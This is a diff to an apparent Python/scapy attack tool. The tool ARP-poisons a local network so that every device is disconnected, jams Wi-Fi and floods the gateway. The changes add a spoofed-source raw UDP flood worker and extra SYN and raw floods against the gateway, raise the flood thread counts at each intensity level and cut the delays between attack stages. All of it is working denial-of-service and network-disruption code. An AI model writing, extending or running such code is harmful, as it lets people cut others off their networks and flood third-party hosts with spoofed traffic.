@@ -40,7 +40,7 @@ except Exception:
 
 from scapy.all import (
     conf, get_if_hwaddr, sendp, srp, srp1,
-    Ether, ARP, IP, UDP, TCP, BOOTP, DHCP,
+    Ether, ARP, IP, UDP, TCP, ICMP, Raw, BOOTP, DHCP,
     IPv6, ICMPv6ND_NA, ICMPv6ND_RA, ICMPv6NDOptDstLLAddr, ICMPv6EchoRequest,
 )
 
@@ -758,14 +758,14 @@ def log(msg):
 
 
 SCALE = {
-    "low":    {"mult": 0.50, "udp": 2,  "tcp": 6,  "web": 2,  "conns": 12, "pipe": 2,
-               "slow": 8,  "rudy": 8,  "tls": 2,  "tlsreq": 2,  "syn": 1},
-    "medium": {"mult": 1.00, "udp": 4,  "tcp": 12, "web": 4,  "conns": 24, "pipe": 2,
-               "slow": 24, "rudy": 24, "tls": 4,  "tlsreq": 6,  "syn": 1},
-    "high":   {"mult": 1.70, "udp": 6,  "tcp": 20, "web": 8,  "conns": 48, "pipe": 3,
-               "slow": 48, "rudy": 48, "tls": 6,  "tlsreq": 12, "syn": 2},
-    "insane": {"mult": 2.60, "udp": 10, "tcp": 32, "web": 12, "conns": 64, "pipe": 4,
-               "slow": 96, "rudy": 96, "tls": 10, "tlsreq": 24, "syn": 3},
+    "low":    {"mult": 0.60, "udp": 4,  "tcp": 10, "web": 3,  "conns": 24,  "pipe": 2,
+               "slow": 16, "rudy": 16, "tls": 3,  "tlsreq": 4,  "syn": 2, "raw": 1},
+    "medium": {"mult": 1.00, "udp": 8,  "tcp": 20, "web": 6,  "conns": 48,  "pipe": 3,
+               "slow": 40, "rudy": 40, "tls": 5,  "tlsreq": 8,  "syn": 3, "raw": 2},
+    "high":   {"mult": 1.80, "udp": 14, "tcp": 36, "web": 10, "conns": 80,  "pipe": 4,
+               "slow": 72, "rudy": 72, "tls": 8,  "tlsreq": 16, "syn": 5, "raw": 3},
+    "insane": {"mult": 3.00, "udp": 24, "tcp": 64, "web": 16, "conns": 120, "pipe": 6,
+               "slow": 140, "rudy": 140, "tls": 14, "tlsreq": 32, "syn": 8, "raw": 5},
 }
 
 _TLS_PORTS = (443, 8443, 9443, 4443)
@@ -1192,7 +1192,7 @@ class Engine:
         try:
             subnet = str(ipaddress.ip_network(net["myip"] + "/24", strict=False))
             ans, _ = srp(Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=subnet),
-                         iface=net["iface"], timeout=2, verbose=0)
+                         iface=net["iface"], timeout=1.2, verbose=0)
             return [(r.psrc, r.hwsrc) for _, r in ans
                     if r.psrc not in (net["myip"], net["gw"])]
         except Exception as ex:
@@ -1240,7 +1240,7 @@ class Engine:
         """Continuous neighbour-table poisoning — this is what keeps every
         device disconnected for as long as the attack runs."""
         ev = self.stop_ev
-        gap = 0.12 if self.attack == "ddos" else 0.22
+        gap = 0.09 if self.attack == "ddos" else 0.18
         while not ev.is_set():
             try:
                 self._poison_v4()
@@ -1333,7 +1333,30 @@ class Engine:
                 except Exception:
                     pass
 
-    def _spawn_floods(self, gw):
+    def _raw_udp_worker(self, ip, iface, hopmac, batch):
+        """Raw spoofed-source UDP/ICMP flood (Npcap). Randomised source IPs and
+        ports, random payload sizes — hits DNS/QUIC/HTTP ports at line rate."""
+        ev = self.stop_ev
+        while not ev.is_set():
+            pkts = []
+            for _ in range(batch):
+                src = "%d.%d.%d.%d" % (random.randint(1, 223), random.randint(0, 255),
+                                       random.randint(0, 255), random.randint(1, 254))
+                dport = random.choice((53, 80, 123, 443, 8080, 8443))
+                sport = random.randint(1024, 65535)
+                payload = os.urandom(random.randint(20, 900))
+                pkts.append(Ether(dst=hopmac) /
+                            IP(src=src, dst=ip, ttl=random.randint(48, 128)) /
+                            UDP(sport=sport, dport=dport) / Raw(payload))
+            try:
+                sendp(pkts, iface=iface, verbose=0)
+                self.stats["packets"] += len(pkts)
+            except Exception as ex:
+                log("raw udp err %r" % (ex,))
+                self._log("raw udp unavailable")
+                return
+
+    def _spawn_floods(self, gw, net=None):
         sc = SCALE[self.intensity]
         for i in range(sc["udp"]):
             t = threading.Thread(target=self._udp_worker, args=(gw, 53), daemon=True, name="qa-udp%d" % i)
@@ -1343,6 +1366,23 @@ class Engine:
             t = threading.Thread(target=self._tcp_worker, args=(gw, 443), daemon=True, name="qa-tcp%d" % i)
             t.start()
             self._floods.append(t)
+        net = net or self._net
+        if net and net.get("gwmac") and self.family == "ipv4":
+            iface, gwmac = net["iface"], net["gwmac"]
+            batches = {"low": 8, "medium": 18, "high": 34, "insane": 60}
+            for i in range(sc.get("syn", 2)):
+                t = threading.Thread(
+                    target=self._syn_worker,
+                    args=(gw, [53, 80, 443, 8080], iface, gwmac, batches[self.intensity]),
+                    daemon=True, name="qa-gwsyn%d" % i)
+                t.start()
+                self._floods.append(t)
+            for i in range(max(1, sc.get("raw", 2))):
+                t = threading.Thread(
+                    target=self._raw_udp_worker, args=(gw, iface, gwmac, batches[self.intensity]),
+                    daemon=True, name="qa-gwraw%d" % i)
+                t.start()
+                self._floods.append(t)
 
     def _restore_wifi(self, v6):
         net = self._net
@@ -1404,7 +1444,7 @@ class Engine:
             self.stats["victims"] = len(self._victims)
             self.stats["devices"] = len(self._victims) + 2
             self._log("segment sweep: %d hosts found" % len(self._victims))
-            if ev.wait(1.6):
+            if ev.wait(0.9):
                 return
 
             self._set(2, "disconnect all — poisoning neighbour tables")
@@ -1417,7 +1457,7 @@ class Engine:
                                                    daemon=True, name="qa-poison")
             self._poison_thread.start()
             self._log("address resolution hijacked")
-            if ev.wait(2.4):
+            if ev.wait(1.2):
                 return
 
             self._set(3, "jam wifi — saturating airtime")
@@ -1426,12 +1466,12 @@ class Engine:
             except Exception as ex:
                 log("jam err %r" % (ex,))
             self._log("channel saturated")
-            if ev.wait(2.4):
+            if ev.wait(1.2):
                 return
 
             self._set(4, ("DDoS" if ddos else "DoS") + " active — flood engaged")
-            if ddos and not v6:
-                self._spawn_floods(net["gw"])
+            if ddos:
+                self._spawn_floods(net["gw"], net)
             self._log("pressure sustained")
 
             tick = 0
@@ -1451,7 +1491,7 @@ class Engine:
                     self._kick_names()
                     self.stats["victims"] = len(self._victims)
                     self.stats["devices"] = len(self._victims) + 2
-                ev.wait(1.0 if ddos else 1.4)
+                ev.wait(0.8 if ddos else 1.2)
         finally:
             ev.set()
             pt = self._poison_thread
@@ -2010,13 +2050,18 @@ class Engine:
 
         # ── raw SYN flood (IPv4, Npcap)
         syn_on = False
+        raw_on = False
         if ddos and self.family == "ipv4" and hopmac:
-            batches = {"low": 6, "medium": 14, "high": 28, "insane": 48}
+            batches = {"low": 8, "medium": 18, "high": 34, "insane": 60}
             for i in range(sc["syn"]):
                 spawn(self._syn_worker,
                       (ip, ports, iface, hopmac, batches[self.intensity]),
                       "qa-syn%d" % i)
             syn_on = True
+            for i in range(max(1, sc.get("raw", 2))):
+                spawn(self._raw_udp_worker, (ip, iface, hopmac, batches[self.intensity]),
+                      "qa-rawudp%d" % i)
+            raw_on = True
 
         parts = []
         if plain_ports:
@@ -2027,6 +2072,8 @@ class Engine:
             parts.append("tls-req x%d · tls-hello x%d/%d · tls-slow %d" % (
                 tlsreq_threads, tls_threads, tls_conns * tls_threads, slow_n))
         parts.append("syn %s" % (("x%d" % sc["syn"]) if syn_on else "off"))
+        if raw_on:
+            parts.append("raw-udp x%d" % max(1, sc.get("raw", 2)))
         self._log("ports http:%s tls:%s" % (
             ",".join(map(str, plain_ports)) or "-",
             ",".join(map(str, tls_ports)) or "-"))
